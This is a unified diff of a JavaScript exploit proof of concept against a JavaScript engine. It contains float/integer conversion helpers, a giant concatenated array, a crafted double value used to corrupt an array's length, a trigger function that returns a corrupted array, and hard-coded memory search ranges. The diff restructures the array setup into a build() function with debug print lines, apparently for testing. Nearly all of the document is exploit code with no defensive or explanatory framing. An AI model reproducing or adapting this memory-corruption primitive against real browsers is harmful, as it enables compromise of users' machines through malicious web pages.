@@ -26,11 +26,7 @@ function itof(val) {
          return f64_buf[0];
 }
 
-array = Array(0x40000).fill(1.1);
-args = Array(0x100 - 1).fill(array);
 args.push(Array(0x40000 - 4).fill(2.2));
-giant_array = Array.prototype.concat.apply([], args);
-giant_array.splice(giant_array.length, 0, 3.3, 3.3, 3.3);
 
 length_as_double =
     new Float64Array(new BigUint64Array([0x2424242400000001n]).buffer)[0];
@@ -52,13 +48,17 @@ function trigger(array) {
 
 
 
-corrupted_array = trigger(giant_array)[1];
 
 var search_space = [[(0x8040000-8)/8, 0x805b000/8], [(0x805b000)/8, (0x83c1000/8)-1], [0x8400000/8, (0x8701000/8)-1], [0x8740000/8, (0x8ac1000/8)-1], [0x8b00000/8, (0x9101000/8)-1]];
 
 var total = 0, built = false;
 function build() {
-  try { giant_array = Array.prototype.concat.apply([], args); giant_array.splice(giant_array.length, 0, 3.3, 3.3, 3.3); }
+  try {
+    var array = Array(0x40000).fill(1.1);
+    var args = Array(0x100 - 1).fill(array);
+    giant_array = Array.prototype.concat.apply([], args);
+    giant_array.splice(giant_array.length, 0, 3.3, 3.3, 3.3);
+  }
   catch (e) { print('p21224 build-threw ' + e.name); return; }
   built = true; print('p21224 built len=' + giant_array.length); setTimeout(chunk, 200);
 }
